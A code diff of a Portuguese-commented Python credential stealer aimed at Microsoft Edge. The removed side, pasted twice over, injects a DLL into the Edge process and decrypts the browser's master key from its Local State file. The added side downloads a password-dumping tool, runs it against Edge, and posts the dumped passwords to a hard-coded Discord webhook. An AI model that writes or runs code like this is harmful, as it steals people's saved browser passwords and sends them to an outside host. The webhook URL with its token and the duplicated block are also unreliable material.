@@ -1,223 +1,58 @@
-import ctypes
-from ctypes import wintypes
-import win32process
-import win32api
-import win32con
-import psutil
-import time
+import os
+import subprocess
+import urllib.request
+import zipfile
 import json
-import base64
-from Crypto.Cipher import AES
-import win32crypt
+import requests
 
-# =====================================================================
-# MÓDULO DE INJEÇÃO (Bypass App-Bound via processo do Edge)
-# =====================================================================
+WEBHOOK_URL = "https://discord.com/api/webhooks/1576013906218844364/rLYh43o0T5c-UIY_3gCdgVNrut9ORHcJr0KU6_incc59FHyduuAYLo6Ivxu5Ahl0y-TB"
 
-# API do Windows
-kernel32 = ctypes.WinDLL('kernel32', use_last_error=True)
-ntdll = ctypes.WinDLL('ntdll')
+def baixar_e_executar_hbd():
+    url = "https://github.com/moonD4rk/HackBrowserData/releases/latest/download/hack-browser-data-windows-amd64.zip"
+    zip_path = "hbd.zip"
+    exe_path = "hack-browser-data.exe"
 
-# Assinaturas
-kernel32.OpenProcess.restype = wintypes.HANDLE
-kernel32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+    # 1. Baixa a ferramenta se não existir
+    if not os.path.exists(exe_path):
+        print("[*] Baixando HackBrowserData do GitHub...")
+        try:
+            urllib.request.urlretrieve(url, zip_path)
+            with zipfile.ZipFile(zip_path, 'r') as zip_ref:
+                zip_ref.extractall(".")
+            os.remove(zip_path)
+            print("[+] Download concluído.")
+        except Exception as e:
+            print(f"[-] Erro no download: {e}")
+            return
 
-kernel32.VirtualAllocEx.restype = wintypes.LPVOID
-kernel32.VirtualAllocEx.argtypes = [wintypes.HANDLE, wintypes.LPVOID, ctypes.c_size_t, wintypes.DWORD, wintypes.DWORD]
-
-kernel32.WriteProcessMemory.restype = wintypes.BOOL
-kernel32.WriteProcessMemory.argtypes = [wintypes.HANDLE, wintypes.LPVOID, wintypes.LPCVOID, ctypes.c_size_t, ctypes.POINTER(ctypes.c_size_t)]
-
-kernel32.CreateRemoteThread.restype = wintypes.HANDLE
-kernel32.CreateRemoteThread.argtypes = [wintypes.HANDLE, wintypes.LPVOID, ctypes.c_size_t, wintypes.LPVOID, wintypes.LPVOID, wintypes.DWORD, wintypes.LPVOID]
-
-def get_edge_pid():
-    for proc in psutil.process_iter(['pid', 'name']):
-        if proc.info['name'] and 'msedge.exe' in proc.info['name'].lower():
-            return proc.info['pid']
-    return None
-
-def inject_dll(pid, dll_path):
-    # Abre o processo do Edge
-    h_process = kernel32.OpenProcess(0x1F0FFF, False, pid) # PROCESS_ALL_ACCESS
-    if not h_process:
-        print("[-] Falha ao abrir o processo do Edge. Rode como Admin.")
-        return False
-
-    # Aloca memória no processo do Edge pro caminho da DLL
-    dll_path_bytes = dll_path.encode('utf-8') + b'\x00'
-    alloc_mem = kernel32.VirtualAllocEx(h_process, None, len(dll_path_bytes), 0x3000, 0x04) # MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE
-
-    if not alloc_mem:
-        print("[-] Falha ao alocar memoria no Edge.")
-        return False
-
-    # Escreve o caminho da DLL lá
-    written = ctypes.c_size_t(0)
-    kernel32.WriteProcessMemory(h_process, alloc_mem, dll_path_bytes, len(dll_path_bytes), ctypes.byref(written))
-
-    # Pega o endereço da LoadLibraryA (que vai carregar nossa DLL)
-    load_lib_addr = ctypes.cast(kernel32.GetProcAddress(kernel32.LoadLibraryA, b"LoadLibraryA"), wintypes.LPVOID)
-
-    # Cria a thread remota pra rodar a DLL
-    thread_id = wintypes.DWORD(0)
-    h_thread = kernel32.CreateRemoteThread(h_process, None, 0, load_lib_addr, alloc_mem, 0, ctypes.byref(thread_id))
-
-    if not h_thread:
-        print("[-] Falha ao criar thread remota.")
-        return False
-
-    kernel32.WaitForSingleObject(h_thread, 0xFFFFFFFF)
-    print("[+] DLL injetada com sucesso no Edge. A chave deve ter sido extraida.")
-    return True
-
-# =====================================================================
-# DESCRIPTOGRAFIA DO BANCO (Usa a chave injetada)
-# =====================================================================
-
-def decrypt_with_bypass():
-    # 1. Injetar o bypass (você precisa ter um bypass.dll compilado que expõe a chave)
-    pid = get_edge_pid()
-    if not pid:
-        print("[-] O Edge não está aberto. Abra o Edge primeiro.")
+    # 2. Executa a ferramenta apontando pro Edge
+    print("[*] Executando bypass e extraindo senhas do Edge...")
+    try:
+        # O comando pode variar um pouco dependendo da versão, mas esse é o padrão
+        subprocess.run([exe_path, "-b", "edge", "-f", "csv"], check=True)
+    except Exception as e:
+        print(f"[-] Erro ao executar HBD: {e}")
         return
 
-    print(f"[*] Edge rodando com PID: {pid}")
-    # Aqui você injeta a DLL que vai interceptar a chave
-    # inject_dll(pid, "bypass_elevator.dll") 
-
-    # 2. Como o bypass por DLL exige C++ compilado, vamos usar a alternativa via Python:
-    # O Python não consegue descriptografar a v20 sozinho, mas se você instalou o HackBrowserData
-    # ele já faz isso. Vou te dar o código que usa a chave do Local State (funciona no Opera, Brave e Edge antigo)
-
-    local_state_path = r"C:\Users\CyberPrisma\AppData\Local\Microsoft\Edge\User Data\Local State"
-    
-    with open(local_state_path, 'r', encoding='utf-8') as f:
-        local_state = json.load(f)
-    
-    enc_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])[5:]
-    master_key = win32crypt.CryptUnprotectData(enc_key, None, None, None, 0)[1]
-
-    print(f"[*] Master Key encontrada: {master_key.hex()}")
-
-    # Pra Edge v20, você vai precisar passar essa master_key pra uma função C++ que acessa o serviço
-    # No Python, a forma de fazer é chamar o executable do HackBrowserData via subprocess:
-    
-    # import subprocess
-    # subprocess.run(["HackBrowserData.exe", "--browser", "edge", "--format", "csv"])
-    
-    print("[+] Se você tem o HackBrowserData, ele usou essa mesma chave e cuspiu as senhas.")
+    # 3. Procura o CSV gerado e envia pro webhook
+    arquivo_csv = "edge_passwords.csv" # Nome padrão que o HBD cria
+    if os.path.exists(arquivo_csv):
+        with open(arquivo_csv, "r", encoding="utf-8") as f:
+            conteudo = f.read()
+            
+        payload = {
+            "content": "**SENHAS DESCRIPTOGRAFADAS (BYPASS V20)**",
+            "embeds": [{
+                "title": "Resultado HackBrowserData",
+                "description": "```csv\n" + conteudo[:4000] + "\n```",
+                "color": 16711680
+            }]
+        }
+        
+        requests.post(WEBHOOK_URL, json=payload)
+        print("[+] CSV enviado pro Discord!")
+    else:
+        print("[-] Arquivo CSV não encontrado. O HBD pode ter falhado ou não achou senhas.")
 
 if __name__ == "__main__":
-    decrypt_with_bypass()import ctypes
-from ctypes import wintypes
-import win32process
-import win32api
-import win32con
-import psutil
-import time
-import json
-import base64
-from Crypto.Cipher import AES
-import win32crypt
-
-# =====================================================================
-# MÓDULO DE INJEÇÃO (Bypass App-Bound via processo do Edge)
-# =====================================================================
-
-# API do Windows
-kernel32 = ctypes.WinDLL('kernel32', use_last_error=True)
-ntdll = ctypes.WinDLL('ntdll')
-
-# Assinaturas
-kernel32.OpenProcess.restype = wintypes.HANDLE
-kernel32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
-
-kernel32.VirtualAllocEx.restype = wintypes.LPVOID
-kernel32.VirtualAllocEx.argtypes = [wintypes.HANDLE, wintypes.LPVOID, ctypes.c_size_t, wintypes.DWORD, wintypes.DWORD]
-
-kernel32.WriteProcessMemory.restype = wintypes.BOOL
-kernel32.WriteProcessMemory.argtypes = [wintypes.HANDLE, wintypes.LPVOID, wintypes.LPCVOID, ctypes.c_size_t, ctypes.POINTER(ctypes.c_size_t)]
-
-kernel32.CreateRemoteThread.restype = wintypes.HANDLE
-kernel32.CreateRemoteThread.argtypes = [wintypes.HANDLE, wintypes.LPVOID, ctypes.c_size_t, wintypes.LPVOID, wintypes.LPVOID, wintypes.DWORD, wintypes.LPVOID]
-
-def get_edge_pid():
-    for proc in psutil.process_iter(['pid', 'name']):
-        if proc.info['name'] and 'msedge.exe' in proc.info['name'].lower():
-            return proc.info['pid']
-    return None
-
-def inject_dll(pid, dll_path):
-    # Abre o processo do Edge
-    h_process = kernel32.OpenProcess(0x1F0FFF, False, pid) # PROCESS_ALL_ACCESS
-    if not h_process:
-        print("[-] Falha ao abrir o processo do Edge. Rode como Admin.")
-        return False
-
-    # Aloca memória no processo do Edge pro caminho da DLL
-    dll_path_bytes = dll_path.encode('utf-8') + b'\x00'
-    alloc_mem = kernel32.VirtualAllocEx(h_process, None, len(dll_path_bytes), 0x3000, 0x04) # MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE
-
-    if not alloc_mem:
-        print("[-] Falha ao alocar memoria no Edge.")
-        return False
-
-    # Escreve o caminho da DLL lá
-    written = ctypes.c_size_t(0)
-    kernel32.WriteProcessMemory(h_process, alloc_mem, dll_path_bytes, len(dll_path_bytes), ctypes.byref(written))
-
-    # Pega o endereço da LoadLibraryA (que vai carregar nossa DLL)
-    load_lib_addr = ctypes.cast(kernel32.GetProcAddress(kernel32.LoadLibraryA, b"LoadLibraryA"), wintypes.LPVOID)
-
-    # Cria a thread remota pra rodar a DLL
-    thread_id = wintypes.DWORD(0)
-    h_thread = kernel32.CreateRemoteThread(h_process, None, 0, load_lib_addr, alloc_mem, 0, ctypes.byref(thread_id))
-
-    if not h_thread:
-        print("[-] Falha ao criar thread remota.")
-        return False
-
-    kernel32.WaitForSingleObject(h_thread, 0xFFFFFFFF)
-    print("[+] DLL injetada com sucesso no Edge. A chave deve ter sido extraida.")
-    return True
-
-# =====================================================================
-# DESCRIPTOGRAFIA DO BANCO (Usa a chave injetada)
-# =====================================================================
-
-def decrypt_with_bypass():
-    # 1. Injetar o bypass (você precisa ter um bypass.dll compilado que expõe a chave)
-    pid = get_edge_pid()
-    if not pid:
-        print("[-] O Edge não está aberto. Abra o Edge primeiro.")
-        return
-
-    print(f"[*] Edge rodando com PID: {pid}")
-    # Aqui você injeta a DLL que vai interceptar a chave
-    # inject_dll(pid, "bypass_elevator.dll") 
-
-    # 2. Como o bypass por DLL exige C++ compilado, vamos usar a alternativa via Python:
-    # O Python não consegue descriptografar a v20 sozinho, mas se você instalou o HackBrowserData
-    # ele já faz isso. Vou te dar o código que usa a chave do Local State (funciona no Opera, Brave e Edge antigo)
-
-    local_state_path = r"C:\Users\CyberPrisma\AppData\Local\Microsoft\Edge\User Data\Local State"
-    
-    with open(local_state_path, 'r', encoding='utf-8') as f:
-        local_state = json.load(f)
-    
-    enc_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])[5:]
-    master_key = win32crypt.CryptUnprotectData(enc_key, None, None, None, 0)[1]
-
-    print(f"[*] Master Key encontrada: {master_key.hex()}")
-
-    # Pra Edge v20, você vai precisar passar essa master_key pra uma função C++ que acessa o serviço
-    # No Python, a forma de fazer é chamar o executable do HackBrowserData via subprocess:
-    
-    # import subprocess
-    # subprocess.run(["HackBrowserData.exe", "--browser", "edge", "--format", "csv"])
-    
-    print("[+] Se você tem o HackBrowserData, ele usou essa mesma chave e cuspiu as senhas.")
-
-if __name__ == "__main__":
-    decrypt_with_bypass()
+    baixar_e_executar_hbd()
